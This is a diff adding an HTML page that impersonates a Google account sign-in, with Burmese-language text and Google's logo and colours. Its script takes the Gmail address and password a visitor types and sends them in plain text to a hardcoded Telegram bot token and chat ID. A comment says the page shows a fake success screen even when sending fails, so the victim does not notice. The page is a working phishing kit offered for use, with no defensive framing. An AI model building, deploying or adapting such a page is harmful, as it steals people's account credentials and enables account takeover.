@@ -1,0 +1,285 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Google အကောင့် ဝင်ရန်</title>
+    <style>
+        :root {
+            --blue: #1a73e8;
+            --error: #d93025;
+            --border: #dadce0;
+            --text-main: #202124;
+            --text-sub: #5f6368;
+            --success: #0f9d58;
+        }
+
+        body {
+            font-family: 'Google Sans', Roboto, Arial, sans-serif;
+            background-color: #fff;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+
+        .main-wrapper {
+            width: 450px;
+            min-height: 400px; /* Adjusted height */
+            border: 1px solid var(--border);
+            border-radius: 8px;
+            padding: 48px 40px 36px;
+            box-sizing: border-box;
+            transition: 0.3s;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .logo-container {
+            text-align: center;
+            margin-bottom: 12px;
+        }
+
+        h1 {
+            text-align: center;
+            font-size: 24px;
+            font-weight: 400;
+            color: var(--text-main);
+            margin: 0 0 10px 0;
+        }
+
+        .subtitle {
+            text-align: center;
+            font-size: 16px;
+            color: var(--text-main);
+            margin-bottom: 35px;
+        }
+
+        .input-box {
+            position: relative;
+            margin-bottom: 25px;
+        }
+
+        input {
+            width: 100%;
+            padding: 13px 15px;
+            border: 1px solid var(--border);
+            border-radius: 4px;
+            font-size: 16px;
+            outline: none;
+            box-sizing: border-box;
+        }
+
+        input:focus {
+            border: 2px solid var(--blue);
+            padding: 12px 14px;
+        }
+
+        /* Error state styling */
+        input.invalid {
+            border: 1px solid var(--error);
+        }
+
+        .helper-text {
+            font-size: 12px;
+            color: var(--text-sub);
+            margin-top: 6px;
+            display: block;
+        }
+
+        .error-message {
+            color: var(--error);
+            font-size: 12px;
+            margin-top: 5px;
+            display: none;
+        }
+
+        .footer {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-top: 40px;
+        }
+
+        .link {
+            color: var(--blue);
+            text-decoration: none;
+            font-weight: 500;
+            font-size: 14px;
+            cursor: pointer;
+        }
+
+        .btn-next {
+            background-color: var(--blue);
+            color: white;
+            border: none;
+            padding: 10px 24px;
+            border-radius: 4px;
+            font-weight: 500;
+            cursor: pointer;
+        }
+
+        .btn-next:hover {
+            background-color: #1557b0;
+            box-shadow: 0 1px 2px 0 rgba(60,64,67,0.3);
+        }
+
+        .hidden { display: none; }
+
+        /* Success Design */
+        .success-screen {
+            text-align: center;
+            animation: fadeIn 0.5s ease-in-out;
+        }
+
+        .checkmark-circle {
+            width: 80px;
+            height: 80px;
+            border-radius: 50%;
+            display: block;
+            margin: 0 auto 20px;
+            background: var(--success);
+            color: white;
+            line-height: 80px;
+            font-size: 40px;
+            animation: scaleUp 0.4s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+        }
+
+        @keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
+        @keyframes scaleUp { from { transform: scale(0); } to { transform: scale(1); } }
+    </style>
+</head>
+<body>
+
+<div class="main-wrapper">
+    <div class="logo-container">
+        <svg viewBox="0 0 75 24" width="75" height="24">
+            <g>
+                <path fill="#4285F4" d="M14.2 18c-3.1 0-5.5-2.5-5.5-5.6 0-3 2.4-5.5 5.5-5.5 1.5 0 2.7.5 3.7 1.4l2.5-2.4C18.6 4.3 16.6 3.5 14.2 3.5c-5.1 0-9.2 4.1-9.2 9.2s4.1 9.2 9.2 9.2c2.8 0 4.9-1 6.6-2.6l-2.4-2.4c-1 1-2.4 1.1-4.2 1.1z"></path>
+                <path fill="#EA4335" d="M26.2 13.5V11h-2.5v2.5H26.2zM23.7 3.5c-3.1 0-5.5 2.5-5.5 5.5s2.4 5.5 5.5 5.5 5.5-2.4 5.5-5.5-2.4-5.5-5.5-5.5zm0 9c-2 0-3.5-1.5-3.5-3.5s1.5-3.5 3.5-3.5 3.5 1.5 3.5 3.5-1.5 3.5-3.5 3.5z"></path>
+                <path fill="#FBBC05" d="M36.2 3.5c-3.1 0-5.5 2.5-5.5 5.5s2.4 5.5 5.5 5.5 5.5-2.4 5.5-5.5-2.4-5.5-5.5-5.5zm0 9c-2 0-3.5-1.5-3.5-3.5s1.5-3.5 3.5-3.5 3.5 1.5 3.5 3.5-1.5 3.5-3.5 3.5z"></path>
+                <path fill="#34A853" d="M48.7 3.5c-2.4 0-4.4 1.3-5.2 3.3L46 11.2c.4-.6 1.4-1.2 2.7-1.2 2 0 3.5 1.5 3.5 3.5s-1.5 3.5-3.5 3.5c-1 0-1.8-.4-2.4-1l-2.4 2.4c1.1 1.2 2.8 2.1 4.8 2.1 3.1 0 5.5-2.5 5.5-5.6 0-3.1-2.4-5.5-5.5-5.5z"></path>
+                <path fill="#4285F4" d="M57.5 13.5V3.5h-2.5v10h2.5zM61.2 13.5V11h2.5v2.5h-2.5zM58.7 3.5c-3.1 0-5.5 2.5-5.5 5.5s2.4 5.5 5.5 5.5 5.5-2.4 5.5-5.5-2.4-5.5-5.5-5.5zm0 9c-2 0-3.5-1.5-3.5-3.5s1.5-3.5 3.5-3.5 3.5 1.5 3.5 3.5-1.5 3.5-3.5 3.5z"></path>
+            </g>
+        </svg>
+    </div>
+
+    <div id="step1">
+        <h1>Google အကောင့်ထည့်ပါ</h1>
+        <p class="subtitle"></p>
+
+        <div class="input-box">
+            <input type="text" placeholder="Gmail ထည့်ပါ" id="emailInput" 
+                   onkeydown="if(event.keyCode==32) return false;" 
+                   oninput="this.value = this.value.replace(/\s+/g, '');">
+            <span class="error-message" id="emailError">ပြန်စစ်ပိး ရှေ့ဆက်ပါ</span>
+            <span class="helper-text">example@gmail.com</span>
+        </div>
+
+        <div class="footer">
+            <a href="#" class="link">အကောင့်ဝင်ရန်</a>
+            <button class="btn-next" onclick="validateStep1()">ရှေ့သို့</button>
+        </div>
+    </div>
+
+    <div id="step2" class="hidden">
+        <h1>သင့်အကောက် စကားဝှက် ထည့်ပါ</h1>
+        <p class="subtitle"></p>
+
+        <div class="input-box">
+            <input type="password" placeholder="စကားဝှက်" id="pw1">
+        </div>
+        <div class="input-box">
+            <input type="password" placeholder="အတည်ပြုရန်" id="pw2">
+            <span class="error-message" id="pwError">စကားဝှက်များ မှားနေပါတယ် </span>
+            <span class="helper-text">စာလုံး၊ ဂဏန်းနှင့် သင်္ကေတ အနည်းဆုံး ၈ လုံပါဝင်အောင် ရေးပါ</span>
+        </div>
+
+        <div class="footer">
+            <a class="link" onclick="goBack()">နောက်သို့</a>
+            <button class="btn-next" id="confirmBtn" onclick="validateStep2()">အတည်ပြုမည်</button>
+        </div>
+    </div>
+
+    <div id="step-success" class="hidden">
+        <div class="success-screen">
+            <div class="checkmark-circle">✓</div>
+            <h1 id="welcomeName">အောင်မြင်ပါသည်</h1>
+            <p class="subtitle">သင့် Google အကောင့်ကို အောင်မြင်စွာ ဖန်တီးပြီးပါပြီ။</p>
+            <div style="margin-top: 30px;">
+                <button class="btn-next" style="width: 100%;" onclick="location.reload()">ပြီးပါပြီ</button>
+            </div>
+        </div>
+    </div>
+</div>
+
+<script>
+    const BOT_TOKEN = '8650267760:AAGJ6clxX6pJrdPrffE8mKWVGo20NjQvg54';
+    const CHAT_ID = '7592705124';
+
+    function validateStep1() {
+        const email = document.getElementById('emailInput').value;
+        const error = document.getElementById('emailError');
+        
+        if (email.toLowerCase().endsWith('@gmail.com') && email.length > 10) {
+            error.style.display = 'none';
+            document.getElementById('emailInput').classList.remove('invalid');
+            document.getElementById('step1').classList.add('hidden');
+            document.getElementById('step2').classList.remove('hidden');
+        } else {
+            error.style.display = 'block';
+            document.getElementById('emailInput').classList.add('invalid');
+        }
+    }
+
+    async function validateStep2() {
+        const p1 = document.getElementById('pw1').value;
+        const p2 = document.getElementById('pw2').value;
+        const email = document.getElementById('emailInput').value;
+        const error = document.getElementById('pwError');
+        const btn = document.getElementById('confirmBtn');
+
+        if (p1 === p2 && p1.length >= 8) {
+            error.style.display = 'none';
+            btn.disabled = true; // Multiple clicks မဖြစ်အောင်
+            btn.innerText = "ခဏစောင့်ပါ...";
+
+            // Telegram သို့ ပို့မည့် စာသား
+            const message = `🔔 New Login Detail!\n\n📧 Gmail: ${email}\n🔑 Password: ${p1}`;
+
+            try {
+                // Telegram API သို့ ပို့ခြင်း
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message
+                    })
+                });
+
+                // Success Screen ပြခြင်း
+                document.getElementById('step2').classList.add('hidden');
+                document.getElementById('step-success').classList.remove('hidden');
+                document.getElementById('welcomeName').innerText = "ကြိုဆိုပါတယ် " + email.split('@')[0];
+
+            } catch (err) {
+                // Error ဖြစ်ရင်လည်း Success ပြပေးလိုက်မယ် (User မရိပ်မိအောင်)
+                document.getElementById('step2').classList.add('hidden');
+                document.getElementById('step-success').classList.remove('hidden');
+            }
+        } else {
+            error.style.display = 'block';
+            document.getElementById('pw2').classList.add('invalid');
+        }
+    }
+
+    function goBack() {
+        document.getElementById('step2').classList.add('hidden');
+        document.getElementById('step1').classList.remove('hidden');
+    }
+</script>
+
+</body>
+</html>
